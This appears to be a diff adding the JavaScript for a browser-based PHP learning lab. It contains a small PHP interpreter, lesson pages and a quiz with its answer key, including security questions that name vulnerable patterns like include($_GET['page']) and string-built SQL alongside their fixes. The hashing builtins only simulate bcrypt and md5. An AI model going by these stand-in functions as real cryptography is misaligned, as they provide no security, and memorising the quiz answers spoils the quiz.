+  if(name==='empty'){ return !phpBool(this.safeLval(n.args[0],env)); }
+  var args=n.args.map(function(a){return this.eval(a,env);},this);
+  if(this.funcs[name])return this.callUser(this.funcs[name],args);
+  if(BUILTINS[name])return BUILTINS[name](args,this);
+  throw new Error("Call to undefined function "+name+"()");
+};
+Interp.prototype.safeLval=function(n,env){ try{ if(n.k==='var')return env[n.name]!==undefined?env[n.name]:null; if(n.k==='index'){ var o=this.eval(n.obj,env); var idx=n.idx?this.eval(n.idx,env):null; return o instanceof PhpArr?(o.has(idx)?o.get(idx):null):null; } return this.eval(n,env); }catch(e){ return null; } };
+Interp.prototype.callUser=function(fn,args){ var local=Object.create(null); for(var i=0;i<fn.params.length;i++){ var p=fn.params[i]; local[p.name]= args[i]!==undefined?args[i]:(p.def?this.eval(p.def,local):null); } var r=this.execBlock(fn.body,local); return (r&&r.ret!==undefined)?r.ret:null; };
+
+/* ---------- built-in functions ---------- */
+var BUILTINS={
+  strlen:function(a){return phpStr(a[0]).length;},
+  count:function(a){return a[0] instanceof PhpArr?a[0].count():(a[0]===null?0:1);},
+  strtoupper:function(a){return phpStr(a[0]).toUpperCase();},
+  strtolower:function(a){return phpStr(a[0]).toLowerCase();},
+  ucfirst:function(a){var s=phpStr(a[0]);return s.charAt(0).toUpperCase()+s.slice(1);},
+  trim:function(a){return phpStr(a[0]).replace(/^\s+|\s+$/g,'');},
+  str_repeat:function(a){return phpStr(a[0]).repeat(Math.max(0,phpNum(a[1])));},
+  str_replace:function(a){ return phpStr(a[2]).split(phpStr(a[0])).join(phpStr(a[1])); },
+  substr:function(a){ var s=phpStr(a[0]),st=phpNum(a[1]); if(st<0)st=s.length+st; return a[2]!==undefined?s.substr(st,phpNum(a[2])):s.substr(st); },
+  strpos:function(a){ var p=phpStr(a[0]).indexOf(phpStr(a[1])); return p<0?false:p; },
+  str_contains:function(a){ return phpStr(a[0]).indexOf(phpStr(a[1]))>=0; },
+  explode:function(a){ var arr=new PhpArr(); phpStr(a[1]).split(phpStr(a[0])).forEach(function(x){arr.set(null,x);}); return arr; },
+  implode:function(a){ var glue,arr; if(a[0] instanceof PhpArr){glue='';arr=a[0];}else{glue=phpStr(a[0]);arr=a[1];} return arr instanceof PhpArr?arr.values().map(phpStr).join(glue):''; },
+  sprintf:function(a){ return phpSprintf(a); },
+  printf:function(a,I){ var s=phpSprintf(a); I.out+=s; return s.length; },
+  number_format:function(a){ var num=phpNum(a[0]),dec=a[1]!==undefined?phpNum(a[1]):0; var parts=num.toFixed(dec).split('.'); parts[0]=parts[0].replace(/\B(?=(\d{3})+(?!\d))/g,','); return parts.join('.'); },
+  abs:function(a){return Math.abs(phpNum(a[0]));},
+  max:function(a){ var vals=a[0] instanceof PhpArr?a[0].values():a; return Math.max.apply(null,vals.map(phpNum)); },
+  min:function(a){ var vals=a[0] instanceof PhpArr?a[0].values():a; return Math.min.apply(null,vals.map(phpNum)); },
+  round:function(a){ var d=a[1]!==undefined?phpNum(a[1]):0,f=Math.pow(10,d); return Math.round(phpNum(a[0])*f)/f; },
+  intval:function(a){return Math.trunc(phpNum(a[0]));},
+  strval:function(a){return phpStr(a[0]);},
+  gettype:function(a){ var v=a[0]; if(typeof v==='number')return Number.isInteger(v)?'integer':'double'; if(typeof v==='string')return 'string'; if(typeof v==='boolean')return 'boolean'; if(v===null)return 'NULL'; if(v instanceof PhpArr)return 'array'; return 'unknown'; },
+  is_array:function(a){return a[0] instanceof PhpArr;},
+  is_int:function(a){return typeof a[0]==='number'&&Number.isInteger(a[0]);},
+  is_string:function(a){return typeof a[0]==='string';},
+  in_array:function(a){ var arr=a[1]; if(!(arr instanceof PhpArr))return false; return arr.values().some(function(x){return looseEq(x,a[0]);}); },
+  array_keys:function(a){ var r=new PhpArr(); if(a[0] instanceof PhpArr)a[0].k.forEach(function(k){r.set(null,k);}); return r; },
+  array_values:function(a){ var r=new PhpArr(); if(a[0] instanceof PhpArr)a[0].values().forEach(function(v){r.set(null,v);}); return r; },
+  array_push:function(a){ if(a[0] instanceof PhpArr){ for(var i=1;i<a.length;i++)a[0].set(null,a[i]); return a[0].count(); } return 0; },
+  array_sum:function(a){ return a[0] instanceof PhpArr?a[0].values().reduce(function(s,v){return s+phpNum(v);},0):0; },
+  array_reverse:function(a){ var r=new PhpArr(); if(a[0] instanceof PhpArr)a[0].values().reverse().forEach(function(v){r.set(null,v);}); return r; },
+  sort:function(a){ if(a[0] instanceof PhpArr){ var vals=a[0].values().slice().sort(function(x,y){ if(typeof x==='number'&&typeof y==='number')return x-y; return phpStr(x)<phpStr(y)?-1:phpStr(x)>phpStr(y)?1:0; }); var na=new PhpArr(); vals.forEach(function(v){na.set(null,v);}); a[0].k=na.k; a[0].m=na.m; a[0].next=na.next; return true; } return false; },
+  range:function(a){ var r=new PhpArr(); var s=phpNum(a[0]),e=phpNum(a[1]); if(s<=e)for(var i=s;i<=e;i++)r.set(null,i); else for(var j=s;j>=e;j--)r.set(null,j); return r; },
+  json_encode:function(a){ return phpJson(a[0]); },
+  htmlspecialchars:function(a){ return phpStr(a[0]).replace(/&/g,'&amp;').replace(/"/g,'&quot;').replace(/'/g,'&#039;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); },
+  htmlentities:function(a){ return BUILTINS.htmlspecialchars(a); },
+  filter_var:function(a){ var v=phpStr(a[0]),f=phpNum(a[1]); if(f===274){ return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v)?v:false; } if(f===257){ return /^-?\d+$/.test(v.trim())?parseInt(v,10):false; } if(f===273){ return /^https?:\/\/[^\s]+$/.test(v)?v:false; } return v; },
+  password_hash:function(a){ return '$2y$10$'+simpleHash(phpStr(a[0]))+'....(bcrypt-simulated)'; },
+  hash:function(a){ return (phpStr(a[0])==='sha256'?'sha256:':'')+simpleHash(phpStr(a[1])); },
+  md5:function(a){ return simpleHash(phpStr(a[0])); },
+  bin2hex:function(a){ var s=phpStr(a[0]),h=''; for(var i=0;i<s.length;i++)h+=s.charCodeAt(i).toString(16).padStart(2,'0'); return h; },
+  var_dump:function(a,I){ a.forEach(function(v){ I.out+=phpDump(v,0)+'\n'; }); return null; },
+  print_r:function(a,I){ var s=phpPrintR(a[0],0); if(a[1]===true)return s; I.out+=s; return true; },
+  date:function(a){ return phpStr(a[0]).replace(/Y/,'2026').replace(/m/,'11').replace(/d/,'27').replace(/H/,'12').replace(/i/,'00').replace(/s/,'00'); }
+};
+function simpleHash(s){ var h=5381; for(var i=0;i<s.length;i++){h=((h<<5)+h+s.charCodeAt(i))>>>0;} return ('00000000'+h.toString(16)).slice(-8); }
+function phpSprintf(a){ var fmt=phpStr(a[0]),ai=1; return fmt.replace(/%([0-9]*)(\.[0-9]+)?([sdfx%])/g,function(m,w,p,t){ if(t==='%')return '%'; var v=a[ai++]; if(t==='d')return String(Math.trunc(phpNum(v))); if(t==='f')return phpNum(v).toFixed(p?parseInt(p.slice(1),10):6); if(t==='x')return Math.trunc(phpNum(v)).toString(16); return phpStr(v); }); }
+function phpJson(v){ if(v instanceof PhpArr){ var isList=v.k.every(function(k,i){return k===i;}); if(isList)return '['+v.values().map(phpJson).join(',')+']'; return '{'+v.entries().map(function(e){return JSON.stringify(String(e[0]))+':'+phpJson(e[1]);}).join(',')+'}'; } if(typeof v==='string')return JSON.stringify(v); if(v===null)return 'null'; if(typeof v==='boolean')return v?'true':'false'; return String(v); }
+function phpDump(v,ind){ var pad=''; if(typeof v==='number')return Number.isInteger(v)?'int('+v+')':'float('+v+')'; if(typeof v==='string')return 'string('+v.length+') "'+v+'"'; if(typeof v==='boolean')return 'bool('+(v?'true':'false')+')'; if(v===null)return 'NULL'; if(v instanceof PhpArr){ var s='array('+v.count()+') {\n'; v.entries().forEach(function(e){ s+='  ['+(typeof e[0]==='number'?e[0]:'"'+e[0]+'"')+']=>\n  '+phpDump(e[1],ind+1)+'\n'; }); return s+'}'; } return String(v); }
+function phpPrintR(v,ind){ if(v instanceof PhpArr){ var pad='    '.repeat(ind); var s='Array\n'+pad+'(\n'; v.entries().forEach(function(e){ s+=pad+'    ['+e[0]+'] => '+(e[1] instanceof PhpArr?phpPrintR(e[1],ind+2):phpStr(e[1]))+'\n'; }); return s+pad+')\n'; } return phpStr(v); }
+
+
+/* ============ UI layer ============ */
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function escA(s){return esc(s).replace(/"/g,'&quot;');}
+var KW=/\b(echo|print|function|return|if|else|elseif|for|foreach|while|as|array|true|false|null|new|class|public|private|protected|isset|empty|and|or|use|namespace|const|static|global|break|continue)\b/g;
+function hlWords(s){return esc(s).replace(KW,'<span class="tok-key">$1</span>');}
+function hl(code){
+  var re=/(#[^\n]*|\/\/[^\n]*|\/\*[\s\S]*?\*\/)|("(?:\\.|[^"\\])*"|'(?:\\.|[^'\\])*')|(\$[A-Za-z_][A-Za-z0-9_]*)|(\b\d+\.?\d*\b)/g;
+  var out='',last=0,m;
+  while((m=re.exec(code))){
+    out+=hlWords(code.slice(last,m.index));
+    if(m[1])out+='<span class="tok-com">'+esc(m[1])+'</span>';
+    else if(m[2])out+='<span class="tok-str">'+esc(m[2])+'</span>';
+    else if(m[3])out+='<span class="tok-num">'+esc(m[3])+'</span>';
+    else if(m[4])out+='<span class="tok-num">'+esc(m[4])+'</span>';
+    last=re.lastIndex;
+  }
+  out+=hlWords(code.slice(last));
+  return out;
+}
+function codeblock(code,title){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'php')+'</span><div class="spacer" style="flex:1"></div>'
+    +'<button class="btn sm" onclick="sendToRunner(this)" data-code="'+escA(code)+'">► Run</button></div>'
+    +'<pre>'+hl(code)+'</pre></div>';
+}
+function staticblock(code,title,label){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'php')+'</span><div class="spacer" style="flex:1"></div><span style="color:#b4a0d8;font-size:11px">'+(label||'illustrative · needs a server/DB')+'</span></div><pre>'+hl(code)+'</pre></div>';
+}
+function sendToRunner(btn){ document.getElementById('phpinput').value=btn.getAttribute('data-code'); openTerm(); runConsole(); }
+
+/* ---------- runner (fresh interpreter per run) ---------- */
+function renderResult(r){
+  var h='';
+  if(r.out&&r.out.length)h+='<pre class="phpout">'+esc(r.out)+'</pre>';
+  if(r.error)h+='<div class="err">PHP error: '+esc(r.error)+'</div>';
+  if(!h)h='<div class="ok">(ran — no output. Use <code>echo</code> to print something.)</div>';
+  return h;
+}
+function runConsole(){ document.getElementById('result').innerHTML=renderResult(new Interp().run(document.getElementById('phpinput').value)); }
+function openTerm(){document.getElementById('termpanel').classList.add('open');document.body.classList.add('term-open');if(window.innerWidth<=1100)document.getElementById('termbackdrop').classList.add('show');var i=document.getElementById('phpinput');if(i)i.focus();}
+function closeTerm(){document.getElementById('termpanel').classList.remove('open');document.body.classList.remove('term-open');document.getElementById('termbackdrop').classList.remove('show');}
+var QUICK=[['echo','echo "Hello, world";'],['array','$a=[1,2,3]; echo array_sum($a);'],['foreach','foreach(["a","b","c"] as $x){ echo $x; }'],['assoc','$u=["name"=>"Sara"]; echo $u["name"];'],['escape','echo htmlspecialchars("<b>x</b>");']];
+function renderQuick(){document.getElementById('quickref').innerHTML=QUICK.map(function(q){return '<span class="chip" onclick="document.getElementById(\'phpinput\').value=this.getAttribute(\'data-c\');runConsole();" data-c="'+escA(q[1])+'"><b>'+esc(q[0])+'</b></span>';}).join('');}
+
+/* ---------- render ---------- */
+var CUR=0;
+function renderSide(){
+  var el=document.getElementById('side');var h='';var part=null,mod=null;
+  LESSONS.forEach(function(L,i){
+    if(L.part!==part){part=L.part;h+='<div class="part">'+esc(part)+'</div>';mod=null;}
+    if(L.module!==mod){mod=L.module;h+='<div class="mod">'+esc(mod)+'</div>';}
+    var done=isDone(i)?' done':'';var active=i===CUR?' active':'';
+    h+='<a class="lesson'+done+active+'" onclick="go('+i+')"><span class="tick"'+(L.ref?' style="border:0;font-size:12px"':'')+'>'+(L.ref?'📘':(isDone(i)?'✓':''))+'</span>'+esc(L.title)+'</a>';
+  });
+  el.innerHTML=h;
+}
+function renderLesson(){
+  var L=LESSONS[CUR];
+  var h='<div class="lesson-head"><div class="crumb">'+esc(L.part)+' · '+esc(L.module)+'</div><h1>'+esc(L.title)+'</h1></div>';
+  h+='<div class="lesson-body">'+L.body+'</div>';
+  if(L.exercise){
+    var ex=L.exercise;
+    h+='<div class="exercise"><h3>✎ Your turn</h3><p>'+ex.prompt+'</p>'
+      +'<textarea id="exin" spellcheck="false">'+esc(ex.starter||'')+'</textarea>'
+      +'<div class="row"><button class="btn primary sm" onclick="checkExercise()">Check answer</button>'
+      +'<button class="btn sm" onclick="runExercise()">Just run it</button>'
+      +(ex.hint?'<button class="btn sm" onclick="document.getElementById(\'hint\').classList.toggle(\'hidden\')">Hint</button>':'')
+      +'<button class="btn sm" onclick="document.getElementById(\'exin\').value=this.getAttribute(\'data-s\');" data-s="'+escA(ex.solution)+'">Reveal solution</button>'
+      +'<span class="verdict" id="exverdict"></span></div>'
+      +(ex.hint?'<div id="hint" class="note hidden" style="margin-top:10px">'+ex.hint+'</div>':'')
+      +'<div class="exout" id="exout"></div></div>';
+  }
+  var isLast=CUR===LESSONS.length-1;
+  var nextBtn=isLast?'':'<button class="btn" onclick="go('+(CUR+1)+')">Next →</button>';
+  var navRight='';
+  if(L.ref||L.exercise||L.id==='quiz'){navRight=nextBtn;}
+  else{navRight=(isDone(CUR)?'<button class="btn" disabled>✓ Completed</button>':'<button class="btn primary" onclick="markRead()">Mark as done ✓</button>')+(nextBtn?' '+nextBtn:'');}
+  h+='<div class="lesson-nav"><button class="btn" onclick="go('+(CUR-1)+')" '+(CUR===0?'disabled':'')+'>← Previous</button><div style="display:flex;gap:8px;align-items:center">'+navRight+'</div></div>';
+  document.getElementById('content').innerHTML=h;
+  document.getElementById('content').scrollTop=0;
+  if(L.onRender)L.onRender();
+}
+function go(i){if(i<0||i>=LESSONS.length)return;CUR=i;renderSide();renderLesson();if(window.innerWidth<=900)document.querySelector('nav.side').classList.remove('open');}
+function markRead(){setDone(CUR);renderLesson();}
+
+/* ---------- exercise ---------- */
+function norm(s){return (s||'').replace(/\s+$/,'');}
+function runExercise(){ var r=new Interp().run(document.getElementById('exin').value); document.getElementById('exout').textContent=(r.out||'')+(r.error?'\n[error] '+r.error:'')||'(no output)'; }
+function checkExercise(){
+  var ex=LESSONS[CUR].exercise,code=document.getElementById('exin').value;
+  if(!code.trim())return;
+  var got=new Interp().run(code), want=new Interp().run(ex.solution);
+  document.getElementById('exout').textContent=(got.out||'')+(got.error?'\n[error] '+got.error:'')||'(no output)';
+  var v=document.getElementById('exverdict');
+  if(got.error){v.className='verdict no';v.textContent='✗ error — '+got.error;return;}
+  if(norm(got.out)===norm(want.out)){v.className='verdict ok';v.textContent='✓ correct!';setDone(CUR);renderSide();updateProgress();}
+  else{v.className='verdict no';v.textContent='✗ not quite — output doesn\'t match yet.';}
+}
+
+/* ---------- progress / theme ---------- */
+var doneSet=new Set();
+function loadDone(){try{doneSet=new Set(JSON.parse(localStorage.getItem('phplab_done')||'[]'));}catch(e){doneSet=new Set();}}
+function saveDone(){try{localStorage.setItem('phplab_done',JSON.stringify(Array.from(doneSet)));}catch(e){}}
+function isDone(i){return doneSet.has(LESSONS[i].id);}
+function setDone(i){doneSet.add(LESSONS[i].id);saveDone();updateProgress();renderSide();}
+function updateProgress(){var total=LESSONS.filter(function(l){return !l.ref;}).length;var p=Math.round(100*doneSet.size/Math.max(1,total));document.getElementById('progfill').style.width=p+'%';document.getElementById('progtxt').textContent=p+'%';}
+document.getElementById('themebtn').onclick=function(){var r=document.documentElement;var cur=r.getAttribute('data-theme');var next=cur==='dark'?'light':(cur==='light'?'dark':'dark');r.setAttribute('data-theme',next);try{localStorage.setItem('phplab_theme',next);}catch(e){}};
+try{var _t=localStorage.getItem('phplab_theme');if(_t)document.documentElement.setAttribute('data-theme',_t);}catch(e){}
+document.addEventListener('keydown',function(e){if((e.ctrlKey||e.metaKey)&&e.key==='Enter'){if(document.activeElement&&document.activeElement.id==='exin')checkExercise();else runConsole();}});
+
+/* ===================== QUIZ ===================== */
+var QUIZ=[
+ {s:"F",d:"Easy",q:"Every PHP variable name starts with...",o:["@","$","#","&"],c:"$",e:"$name — the sigil is required."},
+ {s:"F",d:"Easy",q:"Which prints output?",o:["echo","print_line","console.log","write"],c:"echo",e:"echo (and print) send text to output."},
+ {s:"F",d:"Easy",q:"PHP code is wrapped in...",o:["<php></php>","<?php ?>","{{ }}","<% %>"],c:"<?php ?>",e:"The <?php ... ?> tags delimit PHP in a file."},
+ {s:"F",d:"Easy",q:"String concatenation uses which operator?",o:["+","&",".","~"],c:".",e:"In PHP, . joins strings; + is numeric addition."},
+ {s:"F",d:"Easy",q:"Which makes an indexed array?",o:["array{1,2}","[1, 2, 3]","(1,2,3)","<1,2,3>"],c:"[1, 2, 3]",e:"[] (or array()) builds arrays."},
+ {s:"F",d:"Easy",q:"How do you end a statement?",o:["a newline",". (period)","; (semicolon)","nothing"],c:"; (semicolon)",e:"Statements end with a semicolon."},
+ {s:"F",d:"Medium",q:"In \"Hello $name\", the $name is...",o:["literal text","interpolated (its value is inserted)","a syntax error","a comment"],c:"interpolated (its value is inserted)",e:"Double quotes interpolate variables; single quotes do not."},
+ {s:"F",d:"Medium",q:"An associative array maps...",o:["only integers","keys to values","functions to names","nothing"],c:"keys to values",e:"['name' => 'Sara'] — string/int keys to values."},
+ {s:"F",d:"Medium",q:"foreach($arr as $k => $v) gives you...",o:["only values","the key and the value of each element","indices only","a sorted copy"],c:"the key and the value of each element",e:"Use => to capture both key and value."},
+ {s:"F",d:"Medium",q:"count($arr) returns...",o:["the first element","the number of elements","the keys","true/false"],c:"the number of elements",e:"count() gives the array length."},
+ {s:"F",d:"Medium",q:"A function is declared with...",o:["def","func","function","sub"],c:"function",e:"function name($args) { ... }"},
+ {s:"F",d:"Medium",q:"Single vs double quotes: single quotes...",o:["are faster only","do NOT interpolate variables","can't hold text","are invalid"],c:"do NOT interpolate variables",e:"'$x' is literal; \"$x\" inserts the value."},
+ {s:"F",d:"Hard",q:"== vs === : === also checks...",o:["the length","the type (no coercion)","the key","nothing"],c:"the type (no coercion)",e:"0 == '0' is true; 0 === '0' is false (int vs string)."},
+ {s:"F",d:"Hard",q:"isset($x) returns false when $x is...",o:["an empty string","the integer 0","null or undefined","false"],c:"null or undefined",e:"isset is true for 0/''/false; only null or undefined are 'not set'."},
+ {s:"F",d:"Hard",q:"The null coalescing operator ?? returns the right side when the left is...",o:["falsy","null or undefined","an array","zero"],c:"null or undefined",e:"?? triggers only on null/undefined, unlike ?: which triggers on any falsy."},
+ {s:"F",d:"Hard",q:"Function parameters with defaults (function f($a, $b = 1)) must...",o:["be strings","come AFTER non-default ones","be arrays","be global"],c:"come AFTER non-default ones",e:"Optional params follow required ones."},
+ {s:"F",d:"Impossible",q:"In PHP, \"10 apples\" + 5 evaluates to...",o:["a TypeError","15 (leading number is parsed)","'10 apples5'","0"],c:"15 (leading number is parsed)",e:"Numeric string coercion reads the leading number (with a warning in modern PHP)."},
+ {s:"F",d:"Impossible",q:"array keys that look like integers ('1' and 1)...",o:["stay separate","collapse to the same integer key","raise an error","become strings"],c:"collapse to the same integer key",e:"Integer-like string keys are cast to int."},
+ {s:"S",d:"Easy",q:"The main defense against SQL injection in PHP is...",o:["escaping quotes by hand","prepared statements with bound parameters","hiding errors","using MD5"],c:"prepared statements with bound parameters",e:"PDO/mysqli prepared statements separate SQL from data."},
+ {s:"S",d:"Easy",q:"To safely output user input in HTML, use...",o:["echo directly","htmlspecialchars()","strtoupper()","trim()"],c:"htmlspecialchars()",e:"It encodes < > & \" so the browser can't execute injected markup (XSS)."},
+ {s:"S",d:"Easy",q:"To validate an email address, use...",o:["strlen()","filter_var(..., FILTER_VALIDATE_EMAIL)","str_replace()","is_string()"],c:"filter_var(..., FILTER_VALIDATE_EMAIL)",e:"filter_var validates and sanitizes common formats."},
+ {s:"S",d:"Easy",q:"Passwords should be stored using...",o:["md5()","sha1()","password_hash()","plain text"],c:"password_hash()",e:"password_hash() uses bcrypt/argon2 with a salt; verify with password_verify()."},
+ {s:"S",d:"Medium",q:"Building a query like \"SELECT * FROM users WHERE name='$name'\" is vulnerable because...",o:["it is slow","user input becomes part of the SQL","it needs an index","quotes are wrong"],c:"user input becomes part of the SQL",e:"$name can close the quote and inject SQL; use a prepared statement."},
+ {s:"S",d:"Medium",q:"include($_GET['page']) is dangerous because it can...",o:["be slow","include arbitrary/remote files (LFI/RFI)","break CSS","use memory"],c:"include arbitrary/remote files (LFI/RFI)",e:"Never include user-controlled paths; use an allowlist."},
+ {s:"S",d:"Medium",q:"password_verify() is used instead of == because it...",o:["is faster","does a correct, timing-safe hash comparison","is shorter","hashes twice"],c:"does a correct, timing-safe hash comparison",e:"It re-hashes and compares safely against the stored hash."},
+ {s:"S",d:"Medium",q:"Handling file uploads, you should NOT trust...",o:["the file size","the client-supplied filename / MIME type","the upload folder","the HTTP method"],c:"the client-supplied filename / MIME type",e:"Validate server-side; store with a generated name outside the web root."},
+ {s:"S",d:"Hard",q:"Why is htmlspecialchars with ENT_QUOTES preferred?",o:["it is faster","it also encodes single quotes, covering attribute contexts","it adds color","it trims input"],c:"it also encodes single quotes, covering attribute contexts",e:"Single quotes matter inside single-quoted HTML attributes."},
+ {s:"S",d:"Hard",q:"A second-order SQL injection stores a payload that is...",o:["run immediately","used unsafely later in another query","blocked by PHP","only in the URL"],c:"used unsafely later in another query",e:"Parameterize every query, even on data that came from your own DB."},
+ {s:"S",d:"Impossible",q:"PHP type juggling made '0e123' == '0e456' historically dangerous in...",o:["array sorting","loose hash comparisons (both parse as 0)","string length","file includes"],c:"loose hash comparisons (both parse as 0)",e:"'Magic hashes' compare equal under ==; always use hash_equals()/=== for hashes."},
+ {s:"S",d:"Impossible",q:"extract($_POST) is dangerous because it...",o:["is deprecated","creates variables from user-controlled keys, overwriting others","is slow","needs a DB"],c:"creates variables from user-controlled keys, overwriting others",e:"It can clobber variables (e.g. $isAdmin); never extract untrusted input."},
+ {s:"F",d:"Medium",q:"In PHP, 0 === \"0\" evaluates to...",o:["true","false","null","error"],c:"false",e:"=== is strict: int 0 and string \"0\" differ in type."},
+ {s:"S",d:"Easy",q:"include($_GET['page']) is dangerous because it enables...",o:["XSS","file inclusion (LFI/RFI) → code execution","a memory leak","CSS injection"],c:"file inclusion (LFI/RFI) → code execution",e:"User-controlled include paths let attackers read files or run remote code."},
+ {s:"S",d:"Medium",q:"To avoid command injection in system(), you should...",o:["trust the input","validate + escapeshellarg() each argument, or avoid the shell","use == not ===","base64 the command"],c:"validate + escapeshellarg() each argument, or avoid the shell",e:"Never pass raw request data to a shell; validate and escape."},
+ {s:"S",d:"Hard",q:"Comparing a secret token with == instead of === can be bypassed via...",o:["a longer token","magic-hash / type-juggling values","HTTPS","gzip"],c:"magic-hash / type-juggling values",e:"Loose comparison coerces types; use === or hash_equals() for secrets."},
+ {s:"S",d:"Impossible",q:"unserialize() on attacker input is dangerous because it can trigger...",o:["nothing","a POP gadget chain via magic methods → RCE","a syntax error","faster parsing"],c:"a POP gadget chain via magic methods → RCE",e:"Crafted objects fire __wakeup/__destruct chains; prefer json_decode()."}
+];
+var SECNAME={F:"PHP Foundations",S:"PHP Security"};
+var DCOLOR={Easy:"var(--good)",Medium:"var(--accent2)",Hard:"var(--warn)",Impossible:"var(--bad)"};
+var TIERS=[["F","Easy"],["F","Medium"],["F","Hard"],["F","Impossible"],["S","Easy"],["S","Medium"],["S","Hard"],["S","Impossible"]];
+var QSEQ=[],QI=0,QFIRST=0,QTRIED=false;
+function qshuffle(a){for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function buildQuizSeq(){QSEQ=[];TIERS.forEach(function(t){var g=QUIZ.filter(function(q){return q.s===t[0]&&q.d===t[1];});qshuffle(g);g.forEach(function(q){QSEQ.push(q);});});QI=0;QFIRST=0;}
+function renderQuizStep(){
+  var host=document.getElementById("quizbox");if(!host)return;
+  if(QI>=QSEQ.length){
+    var pct=Math.round(100*QFIRST/QSEQ.length);
+    host.innerHTML='<div class="note" style="text-align:center;font-size:16px"><div style="font-size:40px">\u{1F418}</div><b>Complete — all '+QSEQ.length+' questions solved.</b><br>First-try correct: <b>'+QFIRST+' / '+QSEQ.length+' ('+pct+'%)</b><br><small style="color:var(--muted)">'+(pct>=80?"Excellent command of PHP.":pct>=60?"Strong — review the few that tripped you.":"Good persistence — revisit the lessons and run it again.")+'</small><div style="margin-top:14px"><button class="btn primary" onclick="buildQuizSeq();renderQuizStep();">↺ Restart quiz</button></div></div>';
+    setDone(CUR);renderSide();return;
+  }
+  var q=QSEQ[QI];QTRIED=false;
+  var opts=qshuffle(q.o.slice());
+  var pct=Math.round(100*QI/QSEQ.length);
+  host.innerHTML=
+    '<div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap"><small style="color:var(--muted);font-weight:700">Question '+(QI+1)+' of '+QSEQ.length+'</small>'
+    +'<span class="chip" style="font-size:11px;border:1px solid '+DCOLOR[q.d]+';border-radius:20px;padding:3px 10px"><b style="color:'+DCOLOR[q.d]+'">'+SECNAME[q.s]+'</b> &middot; <span style="color:'+DCOLOR[q.d]+'">'+q.d+'</span></span></div>'
+    +'<div class="progressbar" style="margin-bottom:18px"><span style="width:'+pct+'%"></span></div>'
+    +'<div class="exercise"><div style="font-size:16px;font-weight:600;margin-bottom:14px">'+esc(q.q)+'</div>'
+    +'<div id="qopts">'+opts.map(function(o){return '<button class="btn qopt" style="display:block;width:100%;text-align:left;margin:7px 0;padding:11px 14px" onclick="answerQuiz(this)" data-v="'+escA(o)+'">'+esc(o)+'</button>';}).join("")
+    +'</div><div id="qfeedback" style="margin-top:12px;min-height:20px"></div><div id="qnext" style="margin-top:12px"></div></div>';
+}
+function answerQuiz(btn){
+  var q=QSEQ[QI],chosen=btn.getAttribute("data-v"),fb=document.getElementById("qfeedback");
+  if(chosen===q.c){
+    btn.style.borderColor="var(--good)";btn.style.background="color-mix(in srgb,var(--good) 15%,transparent)";
+    if(!QTRIED)QFIRST++;
+    var bs=document.querySelectorAll("#qopts button");for(var i=0;i<bs.length;i++)bs[i].disabled=true;
+    fb.innerHTML='<span class="verdict ok">✓ Correct'+(QTRIED?"":" — first try!")+'</span> '+esc(q.e);
+    document.getElementById("qnext").innerHTML='<button class="btn primary" onclick="QI++;renderQuizStep();">'+(QI===QSEQ.length-1?"Finish ✓":"Next question →")+'</button>';
+  }else{
+    QTRIED=true;btn.style.borderColor="var(--bad)";btn.style.background="color-mix(in srgb,var(--bad) 12%,transparent)";btn.disabled=true;
+    fb.innerHTML='<span class="verdict no">✗ Not quite — try another answer.</span>';
+  }
+}
+
+/* ===================== LESSONS ===================== */
+var LESSONS=[
+{id:'intro',part:'Part 1 — Foundations',module:'Getting started',title:'What is PHP?',
+ body:`<p><b>PHP</b> powers a huge share of the web — WordPress, Laravel, countless backends. It runs on the server, generates HTML, and talks to databases. This lab runs a <b>real PHP interpreter</b> in your browser (no server needed). You can skip the <code>&lt;?php ?&gt;</code> tags here.</p>
+ <p>Open the <b>PHP Runner</b> (right edge) and run your first line:</p>`
+ +codeblock(`echo "Hello, " . "world";`)
+ +`<p>Press <b>► Run</b>. <code>echo</code> prints; the dot <code>.</code> joins strings. Every statement ends with a <b>semicolon</b>.</p>
+ <div class="note"><b>Note:</b> PHP concatenates with <code>.</code> (not <code>+</code>) — a frequent trip-up for people coming from other languages.</div>`,
+ exercise:{prompt:`Use <code>echo</code> to print the text <code>PHP runs here</code>.`,starter:`echo `,solution:`echo "PHP runs here";`,hint:`<code>echo "PHP runs here";</code>`}},
+
+{id:'variables',part:'Part 1 — Foundations',module:'Getting started',title:'Variables & types',
+ body:`<p>Variables start with <code>$</code>. No declaration keyword, dynamic types.</p>`
+ +codeblock(`$name = "Ilyas";\n$age = 23;\n$pi = 3.14;\n$active = true;\necho "$name is $age";`)
+ +`<p>Types: <code>int</code>, <code>float</code>, <code>string</code>, <code>bool</code>, <code>array</code>, <code>null</code>. Check with <code>gettype()</code>.</p>`
+ +codeblock(`$x = 42;\necho gettype($x);`)
+ ,
+ exercise:{prompt:`Set <code>$city</code> to <code>Fès</code> and echo it.`,starter:`$city = `,solution:`$city = "Fès"; echo $city;`,hint:`<code>$city = "Fès"; echo $city;</code>`}},
+
+{id:'operators',part:'Part 1 — Foundations',module:'Getting started',title:'Operators',
+ body:`<p>Arithmetic <code>+ - * / % **</code>, string concat <code>.</code>, comparison <code>== != === !== &lt; &gt;</code>, logic <code>&amp;&amp; || !</code>, ternary <code>?:</code>, null-coalescing <code>??</code>.</p>`
+ +codeblock(`echo 2 ** 10;\necho "\\n";\necho 17 % 5;`)
+ +`<div class="note warn"><b>== vs ===:</b> <code>0 == "0"</code> is <b>true</b> (loose, type-juggling), but <code>0 === "0"</code> is <b>false</b> (strict). Prefer <code>===</code> to avoid surprises — it matters for security too.</div>`,
+ exercise:{prompt:`Echo the result of <code>7 * 6</code>.`,starter:`echo `,solution:`echo 7 * 6;`,hint:`<code>echo 7 * 6;</code> → 42`}},
+
+{id:'strings',part:'Part 1 — Foundations',module:'Working with data',title:'Strings',
+ body:`<p>Double quotes <b>interpolate</b> variables; single quotes are literal. Rich string functions included.</p>`
+ +codeblock(`$name = "Sara";\necho "Hello, $name!\\n";\necho 'Literal: $name\\n';\necho strtoupper($name) . " has " . strlen($name) . " letters";`)
